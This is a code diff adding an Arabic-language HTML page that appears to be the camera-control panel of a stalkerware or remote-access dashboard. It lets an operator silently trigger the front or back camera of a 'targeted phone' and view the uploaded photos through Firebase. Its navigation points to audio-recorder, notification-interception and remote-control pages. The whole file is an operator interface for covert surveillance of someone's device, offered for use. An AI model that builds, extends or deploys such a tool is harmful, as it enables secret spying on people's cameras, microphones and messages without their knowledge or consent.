@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Matrix Console - مراقبة الكاميرا</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <canvas id="matrixCanvas"></canvas>
+
+    <div class="app-container">
+        <header>
+            <h1>📷 عدسة الكاميرا اللاسلكية // REMOTE CAMERA EYE</h1>
+            <div class="system-status">
+                <span>الكاميرا جاهزة للاستقبال</span>
+                <div class="status-dot"></div>
+            </div>
+        </header>
+
+        <div class="nav-bar">
+            <a href="dashboard.html" class="nav-link">📱 ملخص الجهاز</a>
+            <a href="camera.html" class="nav-link active">📷 مراقبة الكاميرا</a>
+            <a href="audio.html" class="nav-link">🎤 مسجل الصوت</a>
+            <a href="notifications.html" class="nav-link">🔔 الإشعارات الواردة</a>
+            <a href="remote-control.html" class="nav-link">⚙️ تحكم متقدم</a>
+        </div>
+
+        <div class="grid-3" style="grid-template-columns: 1fr 2fr;">
+            <!-- Left panel: Camera trigger commands layout -->
+            <div class="card">
+                <h2>⚙️ لوحة التقاط الإشارات</h2>
+                <p style="font-size: 0.8rem; color: #00aa00; margin-bottom: 20px;">قم باختيار العدسة والتقط صوراً حية لما حول الهاتف المستهدف بشكل فوري وصامت.</p>
+
+                <div class="form-group">
+                    <label>العدسة الافتراضية</label>
+                    <select id="cameraFacing" class="selector">
+                        <option value="BACK">📷 كاميرا خلفية (الأساسية)</option>
+                        <option value="FRONT">🤳 كاميرا أمامية (صورة سيلفي)</option>
+                    </select>
+                </div>
+
+                <button class="btn" onclick="triggerSnapshot()">التقاط الآن // TRIGGER SHOT</button>
+                <div id="captureProgress" style="color: #39ff14; font-size: 0.8rem; margin-top: 15px; text-align: center; display: none; height: 30px;">
+                    🔄 جاري توجيه النبضة والكاميرا...
+                </div>
+            </div>
+
+            <!-- Right panel: Live Captured shot result -->
+            <div class="card">
+                <h2>📸 الصورة الملتقطة الأخيرة // CAPTURED FEED</h2>
+                <div class="video-frame" style="height: 420px; max-width: 100%;">
+                    <img id="cameraCapturePreview" src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='100' height='100' viewBox='0 0 100 100'><rect width='100' height='100' fill='%23050a05'/><text x='50%25' y='50%25' dominant-baseline='middle' text-anchor='middle' fill='%230f0' font-family='monospace' font-size='5'>NO RECENT PHOTO // لا توجد صورة ملتقطة مؤخراً</text></svg>" alt="Captured image">
+                </div>
+                <div style="margin-top: 14px; text-align: left; font-size: 0.8rem; color: #008800;">
+                    توقيت اللقطة: <span id="captureTime" style="color: #00ff00;">--:--:--</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore-compat.js"></script>
+    <script src="matrix.js"></script>
+    <script src="firebase-config.js"></script>
+    <script src="app.js"></script>
+    <script>
+        window.addEventListener('load', () => {
+            window.verifyAuth();
+            
+            // Watch for new screenshot/camera uploads
+            window.bindMirrorFrames((base64Image) => {
+                if (base64Image) {
+                    document.getElementById('cameraCapturePreview').src = "data:image/jpeg;base64," + base64Image;
+                    document.getElementById('captureTime').innerText = new Date().toLocaleTimeString();
+                    document.getElementById('captureProgress').style.display = 'none';
+                }
+            });
+        });
+
+        function triggerSnapshot() {
+            const facing = document.getElementById('cameraFacing').value;
+            const command = facing === "FRONT" ? "CAPTURE_CAMERA_FRONT" : "CAPTURE_CAMERA_BACK";
+            
+            document.getElementById('captureProgress').style.display = 'block';
+            window.sendRemoteCommand(command);
+            
+            setTimeout(() => {
+                document.getElementById('captureProgress').innerText = "📡 تم إرسال الأمر صامت للهاتف... في انتظار تحميل الصورة";
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
